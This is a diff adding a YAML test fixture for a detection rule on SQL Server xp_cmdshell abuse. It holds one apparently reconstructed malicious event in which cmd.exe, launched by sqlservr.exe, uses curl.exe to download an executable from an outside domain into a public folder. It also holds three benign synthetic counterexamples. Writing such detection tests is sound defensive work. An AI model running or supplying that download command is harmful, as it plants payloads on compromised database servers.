@@ -1,0 +1,28 @@
+evidence:
+  - 'commands run through xp_cmdshell used curl.exe and PowerShell to download'
+positives:
+  - name: curl
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\Microsoft SQL Server\MSSQL16.MSSQLSERVER\MSSQL\Binn\sqlservr.exe'
+      CommandLine: '"C:\Windows\System32\cmd.exe" /c curl.exe -o C:\Users\Public\sl\NisSrv.exe http://site.hfgjjkrewjk.com/look/NisSrv.exe'
+negatives:
+  - name: xp_cmdshell without a URL
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\Microsoft SQL Server\MSSQL16.MSSQLSERVER\MSSQL\Binn\sqlservr.exe'
+      CommandLine: '"C:\Windows\System32\cmd.exe" /c dir D:\backup'
+  - name: the same command typed by an administrator
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'cmd.exe /c curl.exe -O https://intranet.example.com/a.zip'
+  - name: crash reporter started by the service
+    origin: synthetic
+    event:
+      Image: 'C:\Program Files\Microsoft SQL Server\MSSQL16.MSSQLSERVER\MSSQL\Binn\SqlDumper.exe'
+      ParentImage: 'C:\Program Files\Microsoft SQL Server\MSSQL16.MSSQLSERVER\MSSQL\Binn\sqlservr.exe'
+      CommandLine: 'SqlDumper.exe 4120 0 0x0110 https://intranet.example.com/'
